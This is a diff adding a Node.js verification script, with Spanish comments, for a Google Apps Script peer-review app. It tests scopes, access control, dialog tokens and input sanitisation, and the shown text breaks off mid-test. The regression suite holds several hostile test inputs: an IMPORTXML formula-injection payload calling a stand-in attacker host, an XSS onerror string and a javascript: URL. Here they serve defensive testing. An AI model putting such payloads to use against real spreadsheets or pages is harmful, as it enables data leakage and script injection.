@@ -1,0 +1,786 @@
+#!/usr/bin/env node
+'use strict';
+
+/**
+ * Gate de verificación local sin dependencias externas (solo módulos nativos de Node.js).
+ * Valida:
+ *  1. Manifiesto appsscript.json, scopes mínimos, @OnlyCurrentDoc e higiene de repositorio.
+ *  2. Compilación de todos los .gs y <script> en .html + allowlist exacta de funciones públicas.
+ *  3. Contrato RPC cliente -> servidor y paso obligatorio de DIALOG_TOKEN en AdminModal.html.
+ *  4. Suite de seguridad y regresión en VM simulando Google Apps Script.
+ */
+
+const fs = require('fs');
+const path = require('path');
+const vm = require('vm');
+const assert = require('assert');
+const crypto = require('crypto');
+const { execFileSync } = require('child_process');
+
+const ROOT = path.resolve(__dirname, '..');
+
+const EXPECTED_SCOPES = [
+  'https://www.googleapis.com/auth/script.container.ui',
+  'https://www.googleapis.com/auth/spreadsheets.currentonly',
+  'https://www.googleapis.com/auth/userinfo.email'
+];
+
+const PUBLIC_FUNCTION_ALLOWLIST = [
+  'doGet',
+  'onOpen',
+  'menuOpenAdminModal',
+  'menuSetupSheets',
+  'menuClearCache',
+  'apiAdminGetStatus',
+  'apiAdminRepairSheets',
+  'apiAdminClearCache',
+  'apiAdminSaveMaintenance',
+  'apiGetInitialState',
+  'apiGetTeacherDashboard',
+  'apiUpdateConfig',
+  'apiSaveQuestions',
+  'apiSaveGroups',
+  'apiSaveStudents',
+  'apiGetGroupReport',
+  'apiGetStudentDashboard',
+  'apiSubmitReview',
+  'apiGetMyGroupFeedback'
+];
+
+function readProjectFile(relPath) {
+  return fs.readFileSync(path.join(ROOT, relPath), 'utf8');
+}
+
+function listProjectFiles(ext) {
+  return fs.readdirSync(ROOT)
+    .filter(function (f) { return f.endsWith(ext); })
+    .sort();
+}
+
+// ==========================================
+// GATE 1: Manifiesto, Scopes e Higiene
+// ==========================================
+function runManifestAndHygieneGate() {
+  const manifest = JSON.parse(readProjectFile('appsscript.json'));
+  assert.strictEqual(manifest.runtimeVersion, 'V8', 'runtimeVersion debe ser V8');
+  assert.ok(manifest.webapp, 'Falta sección webapp en appsscript.json');
+  assert.strictEqual(manifest.webapp.executeAs, 'USER_DEPLOYING', 'executeAs debe ser USER_DEPLOYING');
+  assert.strictEqual(manifest.webapp.access, 'DOMAIN', 'access debe ser DOMAIN');
+
+  const scopes = (manifest.oauthScopes || []).slice().sort();
+  assert.deepStrictEqual(scopes, EXPECTED_SCOPES.slice().sort(), 'oauthScopes debe coincidir exactamente con los scopes mínimos aprobados');
+
+  const gsFiles = listProjectFiles('.gs');
+  assert.ok(gsFiles.length >= 3, 'Se esperan archivos .gs (Config.gs, Model.gs, Code.gs)');
+  gsFiles.forEach(function (file) {
+    const src = readProjectFile(file);
+    assert.ok(src.includes('@OnlyCurrentDoc'), file + ' debe declarar @OnlyCurrentDoc');
+  });
+
+  const legacyJs = ['Code.js', 'Model.js'].filter(function (f) {
+    return fs.existsSync(path.join(ROOT, f));
+  });
+  assert.deepStrictEqual(legacyJs, [], 'No deben quedar archivos heredados Code.js/Model.js');
+
+  const claspIgnore = readProjectFile('.claspignore');
+  ['**/**', '!appsscript.json', '!*.gs', '!*.html'].forEach(function (line) {
+    assert.ok(claspIgnore.includes(line), '.claspignore debe incluir ' + line);
+  });
+
+  const gitIgnore = readProjectFile('.gitignore');
+  assert.ok(gitIgnore.includes('.clasp.json'), '.gitignore debe excluir .clasp.json');
+  assert.ok(gitIgnore.includes('.clasprc.json'), '.gitignore debe excluir .clasprc.json');
+
+  // Higiene pública: verificar que .clasp.json no esté rastreado y que no haya IDs/correos reales en el repo
+  try {
+    const trackedClasp = execFileSync('git', ['ls-files', '.clasp.json', '.clasprc.json'], { cwd: ROOT, encoding: 'utf8' }).trim();
+    assert.strictEqual(trackedClasp, '', '.clasp.json y .clasprc.json nunca deben estar rastreados en Git');
+  } catch (err) {
+    if (err && err.code === 'ERR_ASSERTION') throw err;
+  }
+
+  const allowedSyntheticDomains = new Set([
+    'ejemplo.edu',
+    'uni.edu',
+    'other.org',
+    'dominio.com',
+    'example.com',
+    'evil.test'
+  ]);
+  const filesToScan = fs.readdirSync(ROOT)
+    .filter(function (f) {
+      return !f.startsWith('.git') &&
+        f !== '.clasp.json' &&
+        f !== '.clasprc.json' &&
+        fs.statSync(path.join(ROOT, f)).isFile();
+    })
+    .concat([path.join('tests', 'verify_gamedev_peer_review.js')]);
+
+  const emailScanRegex = /\b[A-Za-z0-9._%+-]+@([A-Za-z0-9.-]+\.[A-Za-z]{2,})\b/g;
+  const sheetIdUrlRegex = /docs\.google\.com\/spreadsheets\/d\/[A-Za-z0-9_-]{25,}/;
+  const driveIdUrlRegex = /drive\.google\.com\/(?:thumbnail\?id=|file\/d\/)[A-Za-z0-9_-]{15,}/;
+
+  filesToScan.forEach(function (f) {
+    const content = readProjectFile(f);
+    assert.ok(!sheetIdUrlRegex.test(content), 'URL de Google Sheets real detectada en ' + f);
+    assert.ok(!driveIdUrlRegex.test(content), 'URL de Drive real detectada en ' + f);
+
+    let em;
+    emailScanRegex.lastIndex = 0;
+    while ((em = emailScanRegex.exec(content)) !== null) {
+      const domain = em[1].toLowerCase();
+      assert.ok(allowedSyntheticDomains.has(domain), 'Correo potencialmente real detectado en ' + f + ': ' + em[0]);
+    }
+  });
+
+  console.log('✓ Gate 1: Manifiesto, scopes mínimos, @OnlyCurrentDoc e higiene OK');
+}
+
+// ==========================================
+// GATE 2: Sintaxis, Allowlist Pública y Cero CDNs
+// ==========================================
+function runSyntaxAndAllowlistGate() {
+  const gsFiles = listProjectFiles('.gs');
+  const foundPublic = [];
+
+  gsFiles.forEach(function (file) {
+    const src = readProjectFile(file);
+    new vm.Script(src, { filename: file });
+
+    const fnRegex = /^function\s+([A-Za-z_$][A-Za-z0-9_$]*)\s*\(/gm;
+    let m;
+    while ((m = fnRegex.exec(src)) !== null) {
+      const fnName = m[1];
+      if (!fnName.endsWith('_')) {
+        foundPublic.push(fnName);
+      }
+    }
+  });
+
+  assert.deepStrictEqual(
+    foundPublic.slice().sort(),
+    PUBLIC_FUNCTION_ALLOWLIST.slice().sort(),
+    'Las funciones globales sin sufijo `_` deben coincidir exactamente con la allowlist'
+  );
+
+  const configSrc = readProjectFile('Config.gs');
+  assert.ok(/const\s+DEV_IMPERSONATE_ENABLED_\s*=\s*false\s*;/.test(configSrc), 'DEV_IMPERSONATE_ENABLED_ debe estar en false');
+  assert.ok(/const\s+DEV_IMPERSONATE_EMAIL_\s*=\s*''\s*;/.test(configSrc), 'DEV_IMPERSONATE_EMAIL_ debe estar vacío');
+
+  const htmlFiles = listProjectFiles('.html');
+  htmlFiles.forEach(function (file) {
+    const html = readProjectFile(file);
+    assert.ok(!/cdn\.tailwindcss\.com|cdn\.jsdelivr\.net|fonts\.googleapis\.com|fonts\.gstatic\.com/i.test(html),
+      file + ' no debe depender de CDNs externos');
+
+    const scriptRegex = /<script\b[^>]*>([\s\S]*?)<\/script>/gi;
+    let sm;
+    let idx = 0;
+    while ((sm = scriptRegex.exec(html)) !== null) {
+      idx++;
+      const sanitizedJs = sm[1].replace(/<\?[\s\S]*?\?>/g, '"__SCRIPTLET__"');
+      new vm.Script(sanitizedJs, { filename: file + '#script' + idx });
+      assert.ok(!/\b(?:alert|confirm|prompt)\s*\(/.test(sanitizedJs), file + ' no debe usar alert()/confirm()/prompt()');
+    }
+  });
+
+  console.log('✓ Gate 2: Sintaxis, allowlist pública (' + foundPublic.length + ' endpoints) y cero CDNs OK');
+}
+
+// ==========================================
+// GATE 3: Contrato RPC Cliente <-> Servidor
+// ==========================================
+function extractBalancedArgs(str, openParenIdx) {
+  let depth = 0;
+  let inSingle = false;
+  let inDouble = false;
+  let inTemplate = false;
+  for (let i = openParenIdx; i < str.length; i++) {
+    const ch = str[i];
+    const prev = i > 0 ? str[i - 1] : '';
+    if (prev === '\\') continue;
+    if (!inDouble && !inTemplate && ch === "'") inSingle = !inSingle;
+    else if (!inSingle && !inTemplate && ch === '"') inDouble = !inDouble;
+    else if (!inSingle && !inDouble && ch === '`') inTemplate = !inTemplate;
+    else if (!inSingle && !inDouble && !inTemplate) {
+      if (ch === '(') depth++;
+      else if (ch === ')') {
+        depth--;
+        if (depth === 0) {
+          return { args: str.slice(openParenIdx + 1, i), endIdx: i };
+        }
+      }
+    }
+  }
+  throw new Error('Paréntesis no balanceados en llamada google.script.run');
+}
+
+function runRpcContractGate() {
+  const htmlFiles = listProjectFiles('.html');
+  let totalCalls = 0;
+
+  htmlFiles.forEach(function (file) {
+    const html = readProjectFile(file);
+    const startRegex = /google\.script\.run\b/g;
+    let sm;
+    while ((sm = startRegex.exec(html)) !== null) {
+      let pos = sm.index + sm[0].length;
+      let targetFn = '';
+      let targetArgs = '';
+
+      while (true) {
+        const rest = html.slice(pos);
+        const chainMatch = /^\s*\.\s*([A-Za-z_$][A-Za-z0-9_$]*)\s*\(/.exec(rest);
+        if (!chainMatch) break;
+        const methodName = chainMatch[1];
+        const openIdx = pos + chainMatch[0].length - 1;
+        const balanced = extractBalancedArgs(html, openIdx);
+        pos = balanced.endIdx + 1;
+
+        if (methodName === 'withSuccessHandler' || methodName === 'withFailureHandler' || methodName === 'withUserObject') {
+          continue;
+        }
+        targetFn = methodName;
+        targetArgs = balanced.args.trim();
+        break;
+      }
+
+      assert.ok(targetFn, file + ' contiene google.script.run sin método destino');
+      totalCalls++;
+      assert.ok(PUBLIC_FUNCTION_ALLOWLIST.includes(targetFn),
+        file + ' invoca RPC no autorizada o inexistente: ' + targetFn);
+
+      if (file === 'AdminModal.html') {
+        assert.ok(targetFn.startsWith('apiAdmin'), 'AdminModal.html debe invocar solo RPCs apiAdmin*: ' + targetFn);
+        assert.ok(targetArgs.startsWith('DIALOG_TOKEN'), 'AdminModal.html debe pasar DIALOG_TOKEN en ' + targetFn);
+      }
+    }
+  });
+
+  assert.ok(totalCalls >= 14, 'Se esperan llamadas RPC verificadas en HTML (encontradas: ' + totalCalls + ')');
+  console.log('✓ Gate 3: Contrato RPC y token de diálogo (' + totalCalls + ' llamadas) OK');
+}
+
+// ==========================================
+// Mocks de Google Apps Script para VM
+// ==========================================
+function createGasSandbox(opts) {
+  const options = opts || {};
+  const sheets = new Map();
+  const cacheStore = new Map();
+  let isLocked = false;
+  let waitLockCount = 0;
+  let releaseLockCount = 0;
+  let lastModalTemplate = null;
+
+  function makeSheet(name) {
+    const grid = []; // 0-indexed rows of arrays
+    const validations = new Map();
+    const formats = new Map();
+
+    function ensureRow(rIdx, cCount) {
+      while (grid.length <= rIdx) grid.push([]);
+      while (grid[rIdx].length < cCount) grid[rIdx].push('');
+    }
+
+    const sheetObj = {
+      getName: function () { return name; },
+      getLastRow: function () {
+        for (let r = grid.length - 1; r >= 0; r--) {
+          if (grid[r].some(function (v) { return v !== '' && v !== null && v !== undefined; })) {
+            return r + 1;
+          }
+        }
+        return 0;
+      },
+      getMaxRows: function () { return Math.max(100, grid.length); },
+      getDataRange: function () {
+        const lastR = sheetObj.getLastRow();
+        let maxC = 1;
+        for (let r = 0; r < lastR; r++) {
+          if (grid[r].length > maxC) maxC = grid[r].length;
+        }
+        return sheetObj.getRange(1, 1, Math.max(1, lastR), maxC);
+      },
+      getRange: function (row, col, numRows, numCols) {
+        const rStart = row - 1;
+        const cStart = col - 1;
+        const rCount = numRows || 1;
+        const cCount = numCols || 1;
+
+        return {
+          getValues: function () {
+            const out = [];
+            for (let r = 0; r < rCount; r++) {
+              const rowArr = [];
+              const srcRow = grid[rStart + r] || [];
+              for (let c = 0; c < cCount; c++) {
+                const v = srcRow[cStart + c];
+                rowArr.push(v === undefined ? '' : v);
+              }
+              out.push(rowArr);
+            }
+            return out;
+          },
+          setValues: function (values) {
+            for (let r = 0; r < values.length; r++) {
+              ensureRow(rStart + r, cStart + values[r].length);
+              for (let c = 0; c < values[r].length; c++) {
+                grid[rStart + r][cStart + c] = values[r][c];
+              }
+            }
+          },
+          clearContent: function () {
+            for (let r = 0; r < rCount; r++) {
+              if (!grid[rStart + r]) continue;
+              for (let c = 0; c < cCount; c++) {
+                if (cStart + c < grid[rStart + r].length) {
+                  grid[rStart + r][cStart + c] = '';
+                }
+              }
+            }
+          },
+          setNumberFormat: function (fmt) {
+            formats.set(row + ':' + col + ':' + rCount + ':' + cCount, fmt);
+          },
+          setDataValidation: function (rule) {
+            validations.set(row + ':' + col, rule);
+          }
+        };
+      },
+      _grid: grid
+    };
+
+    sheets.set(name, sheetObj);
+    return sheetObj;
+  }
+
+  const state = {
+    activeEmail: options.activeEmail !== undefined ? options.activeEmail : 'teacher@uni.edu',
+    effectiveEmail: options.effectiveEmail !== undefined ? options.effectiveEmail : 'teacher@uni.edu',
+    ownerEmail: options.ownerEmail !== undefined ? options.ownerEmail : 'teacher@uni.edu',
+    editors: options.editors !== undefined ? options.editors : ['teacher@uni.edu'],
+    sheets: sheets,
+    getLockStats: function () {
+      return { isLocked: isLocked, waitLockCount: waitLockCount, releaseLockCount: releaseLockCount };
+    },
+    getLastModalTemplate: function () {
+      return lastModalTemplate;
+    }
+  };
+
+  const ssObj = {
+    getSheetByName: function (name) { return sheets.get(name) || null; },
+    insertSheet: function (name) { return makeSheet(name); },
+    getOwner: function () { return { getEmail: function () { return state.ownerEmail; } }; },
+    getEditors: function () {
+      return state.editors.map(function (em) {
+        return { getEmail: function () { return em; } };
+      });
+    },
+    toast: function () {}
+  };
+
+  const sandbox = {
+    console: console,
+    Date: Date,
+    Math: Math,
+    JSON: JSON,
+    Array: Array,
+    Object: Object,
+    String: String,
+    Number: Number,
+    Boolean: Boolean,
+    RegExp: RegExp,
+    Error: Error,
+    Set: Set,
+    Map: Map,
+    parseInt: parseInt,
+    Number_isFinite: Number.isFinite,
+    Logger: { log: function () {} },
+    Utilities: {
+      getUuid: function () { return crypto.randomUUID(); }
+    },
+    Session: {
+      getActiveUser: function () { return { getEmail: function () { return state.activeEmail; } }; },
+      getEffectiveUser: function () { return { getEmail: function () { return state.effectiveEmail; } }; }
+    },
+    LockService: {
+      getScriptLock: function () {
+        return {
+          waitLock: function () {
+            if (isLocked) {
+              throw new Error('LOCK_REENTRANCY_DETECTED');
+            }
+            isLocked = true;
+            waitLockCount++;
+          },
+          releaseLock: function () {
+            if (isLocked) {
+              isLocked = false;
+              releaseLockCount++;
+            }
+          }
+        };
+      }
+    },
+    CacheService: {
+      getScriptCache: function () {
+        return {
+          get: function (k) { return cacheStore.has(k) ? cacheStore.get(k) : null; },
+          put: function (k, v) { cacheStore.set(k, String(v)); },
+          remove: function (k) { cacheStore.delete(k); }
+        };
+      }
+    },
+    SpreadsheetApp: {
+      getActiveSpreadsheet: function () { return ssObj; },
+      getUi: function () {
+        return {
+          createMenu: function () {
+            const menu = {
+              addItem: function () { return menu; },
+              addToUi: function () {}
+            };
+            return menu;
+          },
+          showModalDialog: function () {},
+          alert: function () {}
+        };
+      },
+      newDataValidation: function () {
+        const builder = {
+          requireValueInList: function () { return builder; },
+          setAllowInvalid: function () { return builder; },
+          build: function () { return { type: 'LIST' }; }
+        };
+        return builder;
+      }
+    },
+    HtmlService: {
+      XFrameOptionsMode: { DEFAULT: 'DEFAULT', ALLOWALL: 'ALLOWALL' },
+      createTemplateFromFile: function (name) {
+        const tmpl = {
+          _name: name,
+          dialogToken: '',
+          evaluate: function () {
+            lastModalTemplate = tmpl;
+            const out = {
+              setTitle: function () { return out; },
+              addMetaTag: function () { return out; },
+              setXFrameOptionsMode: function () { return out; },
+              setWidth: function () { return out; },
+              setHeight: function () { return out; },
+              getContent: function () { return '<html></html>'; }
+            };
+            return out;
+          }
+        };
+        return tmpl;
+      },
+      createHtmlOutputFromFile: function () {
+        return { getContent: function () { return '<div>partial</div>'; } };
+      }
+    },
+    _state: state
+  };
+
+  vm.createContext(sandbox);
+  const files = ['Config.gs', 'Model.gs', 'Code.gs'];
+  files.forEach(function (file) {
+    let src = readProjectFile(file);
+    if (options.overrideImpersonate && file === 'Config.gs') {
+      src = src
+        .replace('const DEV_IMPERSONATE_ENABLED_ = false;', 'const DEV_IMPERSONATE_ENABLED_ = true;')
+        .replace("const DEV_IMPERSONATE_EMAIL_ = '';", "const DEV_IMPERSONATE_EMAIL_ = '" + options.overrideImpersonate + "';");
+    }
+    vm.runInContext(src, sandbox, { filename: file });
+  });
+
+  return sandbox;
+}
+
+// ==========================================
+// GATE 4: Suite de Seguridad y Regresión
+// ==========================================
+function runVmSecurityAndRegressionSuite() {
+  const gs = createGasSandbox({
+    activeEmail: 'teacher@uni.edu',
+    effectiveEmail: 'teacher@uni.edu',
+    ownerEmail: 'teacher@uni.edu',
+    editors: ['teacher@uni.edu']
+  });
+
+  // 1. Setup inicial no destructivo y semillas
+  gs.onOpen({});
+  assert.ok(gs.doGet({}), 'doGet debe devolver salida HTML válida');
+  gs.menuSetupSheets();
+  assert.ok(gs._state.sheets.has('Config'));
+  assert.ok(gs._state.sheets.has('Profesorado'));
+  assert.ok(gs._state.sheets.has('Estudiantes'));
+  assert.ok(gs._state.sheets.has('Grupos'));
+  assert.ok(gs._state.sheets.has('Preguntas'));
+  assert.ok(gs._state.sheets.has('Respuestas'));
+  assert.ok(gs._state.sheets.has('Auditoría'));
+
+  // Insertar fila vacía intencional en Profesorado y Estudiantes (prueba de escalada clásica)
+  gs._state.sheets.get('Profesorado').getRange(3, 1, 1, 2).setValues([['', '']]);
+  gs._state.sheets.get('Estudiantes').getRange(2, 1, 1, 3).setValues([['', '', '']]);
+
+  // Cargar grupos (incluyendo código numérico 101 para prueba de coerción), preguntas y estudiantes
+  gs.apiSaveGroups([
+    { code: 'G01', name: 'Pueblo Uno', gameTitle: 'Juego Uno', image: 'https://example.com/g1.png' },
+    { code: 101, name: 'Pueblo Dos', gameTitle: 'Juego Dos', image: '' }
+  ]);
+  gs.apiSaveQuestions([
+    { id: 'Q1', text: 'Jugabilidad', type: 'SCALE_1_10', required: true },
+    { id: 'Q2', text: 'Arte', type: 'SCALE_1_10', required: true },
+    { id: 'Q3', text: 'Comentarios', type: 'TEXT', required: true }
+  ]);
+  gs.apiSaveStudents([
+    { name: 'Estudiante Uno', email: ' Student1@Uni.edu ', group: 'G01' },
+    { name: 'Estudiante Dos', email: 'student2@uni.edu', group: '101' }
+  ]);
+
+  // 2. Fail-Closed ante email vacío (aunque haya filas vacías en Profesorado)
+  gs._state.activeEmail = '';
+  const anonState = gs.apiGetInitialState();
+  assert.strictEqual(anonState.status, 'NO_SESSION_EMAIL');
+  assert.strictEqual(anonState.isTeacher, false);
+  assert.throws(function () { gs.apiGetTeacherDashboard(); });
+
+  // 3. Bloqueo de estudiante en RPCs docentes y de menú
+  gs._state.activeEmail = 'student1@uni.edu';
+  const stInit = gs.apiGetInitialState();
+  assert.strictEqual(stInit.status, 'OK');
+  assert.strictEqual(stInit.isTeacher, false);
+  assert.strictEqual(stInit.studentData.email, 'student1@uni.edu');
+
+  [
+    function () { gs.apiGetTeacherDashboard(); },
+    function () { gs.apiUpdateConfig({ surveyActive: true }); },
+    function () { gs.apiSaveQuestions([]); },
+    function () { gs.apiSaveGroups([]); },
+    function () { gs.apiSaveStudents([]); },
+    function () { gs.apiGetGroupReport('G01'); },
+    function () { gs.menuSetupSheets(); },
+    function () { gs.menuClearCache(); },
+    function () { gs.menuOpenAdminModal(); }
+  ].forEach(function (fn) {
+    assert.throws(fn, /Acceso restringido|UNAUTHORIZED_ADMIN/);
+  });
+
+  // 4. Defensa lateral: dialogToken ausente, forjado o de otro admin
+  gs._state.activeEmail = 'teacher@uni.edu';
+  gs.menuOpenAdminModal();
+  const validToken = gs._state.getLastModalTemplate().dialogToken;
+  assert.ok(validToken, 'menuOpenAdminModal debe emitir dialogToken');
+  assert.ok(gs.apiAdminGetStatus(validToken).sheets.length === 7);
+
+  assert.throws(function () { gs.apiAdminGetStatus(''); }, /INVALID_DIALOG_TOKEN/);
+  assert.throws(function () { gs.apiAdminRepairSheets('forged-token'); }, /INVALID_DIALOG_TOKEN/);
+
+  // Otro editor con token del primer profesor es rechazado
+  gs._state.editors.push('teacher2@uni.edu');
+  gs._state.activeEmail = 'teacher2@uni.edu';
+  assert.throws(function () { gs.apiAdminClearCache(validToken); }, /INVALID_DIALOG_TOKEN/);
+  gs._state.activeEmail = 'teacher@uni.edu';
+
+  // 5. Listas de acceso: BLACKLIST (sin exención docente) > ALLOWED_DOMAINS > MAINTENANCE
+  gs.apiAdminSaveMaintenance(validToken, {
+    maintenanceMode: true,
+    maintenanceMessage: 'Parada técnica',
+    allowedDomains: 'uni.edu',
+    blacklist: 'blocked@uni.edu'
+  });
+
+  // Estudiante en mantenimiento recibe minimalSettings y no ve preguntas/config interna
+  gs._state.activeEmail = 'student1@uni.edu';
+  const maintInit = gs.apiGetInitialState();
+  assert.strictEqual(maintInit.status, 'MAINTENANCE');
+  assert.strictEqual(maintInit.config.maintenanceMessage, 'Parada técnica');
+  assert.strictEqual(Object.prototype.hasOwnProperty.call(maintInit.config, 'blacklist'), false);
+  assert.throws(function () { gs.apiGetStudentDashboard(); });
+
+  // Docente sigue entrando en mantenimiento
+  gs._state.activeEmail = 'teacher@uni.edu';
+  assert.strictEqual(gs.apiGetInitialState().status, 'OK');
+
+  // Blacklist bloquea incluso si el correo se añade a Profesorado
+  gs._state.sheets.get('Profesorado').getRange(4, 1, 1, 2).setValues([['blocked@uni.edu', 'Docente Bloqueado']]);
+  gs._state.activeEmail = 'blocked@uni.edu';
+  const blState = gs.apiGetInitialState();
+  assert.strictEqual(blState.status, 'UNAUTHORIZED');
+  assert.strictEqual(blState.reason, 'BLACKLISTED');
+
+  // Restaurar mantenimiento off y dominio distinto
+  gs._state.activeEmail = 'teacher@uni.edu';
+  gs.apiSaveStudents([
+    { name: 'Estudiante Uno', email: 'student1@uni.edu', group: 'G01' },
+    { name: 'Estudiante Dos', email: 'student2@uni.edu', group: '101' },
+    { name: 'Externo', email: 'ext@other.org', group: 'G01' }
+  ]);
+  gs.apiAdminSaveMaintenance(validToken, {
+    maintenanceMode: false,
+    allowedDomains: 'uni.edu',
+    blacklist: ''
+  });
+  gs._state.activeEmail = 'ext@other.org';
+  const domState = gs.apiGetInitialState();
+  assert.strictEqual(domState.status, 'UNAUTHORIZED');
+  assert.strictEqual(domState.reason, 'DOMAIN_NOT_ALLOWED');
+
+  // 6. Validación en apiSubmitReview y encuesta cerrada / autoevaluación
+  gs._state.activeEmail = 'student1@uni.edu';
+  assert.throws(function () {
+    gs.apiSubmitReview('101', [{ questionId: 'Q1', value: '8' }, { questionId: 'Q2', value: '9' }, { questionId: 'Q3', value: 'Bien' }]);
+  }, /cerrada/);
+
+  // Cuando la encuesta está cerrada, apiGetStudentDashboard difiere la lectura de preguntas
+  assert.strictEqual(gs.apiGetStudentDashboard().questions.length, 0);
+
+  // Activar encuesta
+  gs._state.activeEmail = 'teacher@uni.edu';
+  gs.apiUpdateConfig({ surveyActive: true, showFeedback: false, allowSelfEval: false, highlightTeacherFeedback: false });
+
+  gs._state.activeEmail = 'student1@uni.edu';
+  assert.strictEqual(gs.apiGetStudentDashboard().questions.length, 3);
+
+  // Autoevaluación bloqueada
+  assert.throws(function () {
+    gs.apiSubmitReview('G01', [{ questionId: 'Q1', value: '8' }, { questionId: 'Q2', value: '9' }, { questionId: 'Q3', value: 'Genial' }]);
+  }, /autoevaluación/i);
+
+  // Grupo inexistente
+  assert.throws(function () {
+    gs.apiSubmitReview('NOPE', [{ questionId: 'Q1', value: '8' }, { questionId: 'Q2', value: '9' }, { questionId: 'Q3', value: 'Genial' }]);
+  }, /no existe/);
+
+  // Fuera de rango / no entero / falta obligatoria
+  assert.throws(function () {
+    gs.apiSubmitReview('101', [{ questionId: 'Q1', value: '11' }, { questionId: 'Q2', value: '9' }, { questionId: 'Q3', value: 'Ok' }]);
+  }, /rango/);
+  assert.throws(function () {
+    gs.apiSubmitReview('101', [{ questionId: 'Q1', value: '5' }, { questionId: 'Q2', value: '7' }, { questionId: 'Q3', value: '   ' }]);
+  }, /obligatoria/);
+
+  // Envío válido con intento de Formula Injection y valor numérico como texto
+  gs.apiSubmitReview('101', [
+    { questionId: 'Q1', value: '9' },
+    { questionId: 'Q2', value: '8' },
+    { questionId: 'Q3', value: '=IMPORTXML("https://evil.test","//a")' }
+  ]);
+
+  // Verificar que en Respuestas se prefijó con apóstrofo `'`
+  const respGrid = gs._state.sheets.get('Respuestas')._grid;
+  const textCell = respGrid.find(function (r) { return r[3] === 'Q3'; })[4];
+  assert.strictEqual(textCell, "'=IMPORTXML(\"https://evil.test\",\"//a\")", 'Formula Injection debe neutralizarse en Sheets');
+
+  // Segundo evaluador (profesor) evalúa grupo 101 con respuesta numérica en pregunta TEXT
+  gs._state.activeEmail = 'teacher@uni.edu';
+  gs.apiSubmitReview('101', [
+    { questionId: 'Q1', value: '10' },
+    { questionId: 'Q2', value: '10' },
+    { questionId: 'Q3', value: '42' }
+  ]);
+
+  // 7. RLS en apiGetMyGroupFeedback: oculta isTeacher cuando highlightTeacherFeedback=false
+  gs._state.activeEmail = 'student2@uni.edu';
+  assert.throws(function () { gs.apiGetMyGroupFeedback(); }, /visible/);
+
+  gs._state.activeEmail = 'teacher@uni.edu';
+  gs.apiUpdateConfig({ showFeedback: true, highlightTeacherFeedback: false });
+
+  gs._state.activeEmail = 'student2@uni.edu';
+  const fbHidden = gs.apiGetMyGroupFeedback();
+  assert.strictEqual(fbHidden.highlightTeacherFeedback, false);
+  assert.ok(fbHidden.feedback.length === 6);
+  fbHidden.feedback.forEach(function (entry) {
+    assert.strictEqual(Object.prototype.hasOwnProperty.call(entry, 'isTeacher'), false,
+      'No debe filtrarse isTeacher cuando highlightTeacherFeedback es false');
+  });
+
+  // Cuando highlightTeacherFeedback=true sí se incluye isTeacher
+  gs._state.activeEmail = 'teacher@uni.edu';
+  gs.apiUpdateConfig({ highlightTeacherFeedback: true });
+  gs._state.activeEmail = 'student2@uni.edu';
+  const fbVisible = gs.apiGetMyGroupFeedback();
+  assert.ok(fbVisible.feedback.some(function (entry) { return entry.isTeacher === true; }));
+
+  // 8. LockService balanceado sin reentrancia
+  const lockStats = gs.LockService && gs._state.getLockStats();
+  assert.strictEqual(lockStats.isLocked, false, 'El bloqueo debe liberarse siempre');
+  assert.ok(lockStats.waitLockCount > 0 && lockStats.waitLockCount === lockStats.releaseLockCount,
+    'waitLock y releaseLock deben estar equilibrados');
+
+  // 9. Modo Impersonación Fail-Safe:
+  // 9a) Un NO-desplegador no puede impersonar aunque la bandera estuviera activa
+  const impNonDeployer = createGasSandbox({
+    activeEmail: 'teacher@uni.edu',
+    effectiveEmail: 'teacher@uni.edu',
+    overrideImpersonate: 'student2@uni.edu'
+  });
+  impNonDeployer.menuSetupSheets();
+  impNonDeployer._state.activeEmail = 'student1@uni.edu';
+  assert.strictEqual(impNonDeployer.apiGetInitialState().isImpersonating, false);
+
+  // 9b) El desplegador sí entra en modo simulación, pero sus escrituras fallan en cerrado
+  const impDeployer = createGasSandbox({
+    activeEmail: 'teacher@uni.edu',
+    effectiveEmail: 'teacher@uni.edu',
+    ownerEmail: 'teacher@uni.edu',
+    editors: ['teacher@uni.edu'],
+    overrideImpersonate: 'student1@uni.edu'
+  });
+  impDeployer.menuSetupSheets();
+  impDeployer._state.sheets.get('Estudiantes').getRange(2, 1, 1, 3).setValues([['Estudiante Uno', 'student1@uni.edu', 'G01']]);
+  const impState = impDeployer.apiGetInitialState();
+  assert.strictEqual(impState.status, 'OK');
+  assert.strictEqual(impState.isImpersonating, true);
+  assert.strictEqual(impState.userEmail, 'student1@uni.edu');
+  assert.throws(function () {
+    impDeployer.apiSubmitReview('G01', [{ questionId: 'Q1', value: '7' }]);
+  }, /IMPERSONATION_READ_ONLY/);
+
+  // 10. Helpers cliente en js.html (PeerReviewUtils)
+  const jsHtml = readProjectFile('js.html');
+  const jsMatch = /<script>([\s\S]*?)<\/script>/i.exec(jsHtml);
+  const clientSandbox = { window: {}, Number: Number, String: String, Array: Array, Math: Math, RegExp: RegExp };
+  vm.createContext(clientSandbox);
+  vm.runInContext(jsMatch[1], clientSandbox, { filename: 'js.html' });
+  const utils = clientSandbox.window.PeerReviewUtils;
+
+  assert.strictEqual(utils.escapeHtml('<img src=x onerror="alert(1)">'), '&lt;img src=x onerror=&quot;alert(1)&quot;&gt;');
+  assert.strictEqual(utils.isSafeHttpsUrl('https://drive.google.com/thumbnail?id=abc&sz=w800-h600'), true);
+  assert.strictEqual(utils.isSafeHttpsUrl('javascript:alert(1)'), false);
+  assert.strictEqual(utils.isSafeHttpsUrl('http://insecure.example.com/a.png'), false);
+
+  const csvOut = utils.buildCsvContent(['Nombre', 'Grupo'], [['=SUM(1,2)', 'G01'], ['Ana "Pro"', 'G02']]);
+  assert.ok(csvOut.startsWith('\uFEFF'), 'CSV debe incluir BOM UTF-8');
+  assert.ok(csvOut.includes('"\'=SUM(1,2)"'), 'CSV debe neutralizar Formula Injection');
+  assert.ok(csvOut.includes('"Ana ""Pro"""'), 'CSV debe escapar comillas dobles RFC 4180');
+
+  const parsedCsv = utils.parseCsvText('Nombre;Correo;Grupo\r\n"Pérez, Ana";ana@uni.edu;G01\r\n\r\nLuis;luis@uni.edu;101');
+  assert.strictEqual(parsedCsv.length, 2);
+  assert.strictEqual(parsedCsv[0].name, 'Pérez, Ana');
+  assert.strictEqual(parsedCsv[1].group, '101');
+
+  const svg = utils.renderRadarSvgMarkup(
+    [{ id: 'Q1', text: 'Arte <script>' }, { id: 'Q2', text: 'Audio' }, { id: 'Q3', text: 'Jugabilidad' }],
+    [{ questionId: 'Q1', value: '9' }, { questionId: 'Q2', value: 42 }, { questionId: 'Q3', value: '8' }]
+  );
